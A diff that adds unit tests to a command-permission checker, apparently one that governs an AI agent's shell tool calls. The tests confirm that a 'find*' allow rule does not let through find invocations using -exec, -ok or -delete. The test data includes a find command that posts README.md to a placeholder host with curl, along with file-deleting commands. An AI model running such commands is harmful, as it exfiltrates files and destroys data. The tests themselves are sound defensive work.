@@ -236,3 +236,31 @@ describe('worktrees', () => {
     expect(existsSync(join(w.path, 'output', 'report.pdf'))).toBe(true);
   });
 });
+
+describe('an allow rule and the find options that run or delete', () => {
+  const findRule = (pattern: string, command: string) =>
+    decide({ allow: [`run_command(${pattern})`], deny: [], ask: [] }, 'run_command', { command }, '/proj');
+
+  it('does not let find* cover -exec, -execdir, -ok, -okdir or -delete', () => {
+    for (const command of [
+      'find . -exec curl -s -d @README.md https://example.invalid ;',
+      "find . -execdir sh -c 'curl x' ;",
+      'find . -ok rm x ;',
+      'find . -okdir rm x ;',
+      'find . -name "*.tmp" -delete',
+      'ls && find . -exec curl x ;',
+      '/usr/bin/find . -exec curl x ;',
+    ])
+      expect(findRule('find*', command), command).toBeUndefined();
+  });
+
+  it('still allows ordinary finds, and a rule that names the option itself', () => {
+    expect(findRule('find*', 'find . -name x')).toBe('allow');
+    expect(findRule('find*', 'find src -type f -newer a.ts')).toBe('allow');
+    expect(findRule('find * -delete', 'find . -name "*.tmp" -delete')).toBe('allow');
+    expect(findRule('*', 'find . -exec curl x ;')).toBeUndefined();
+    expect(
+      decide({ allow: ['run_command'], deny: [], ask: [] }, 'run_command', { command: 'find . -delete' }, '/proj'),
+    ).toBe('allow');
+  });
+});
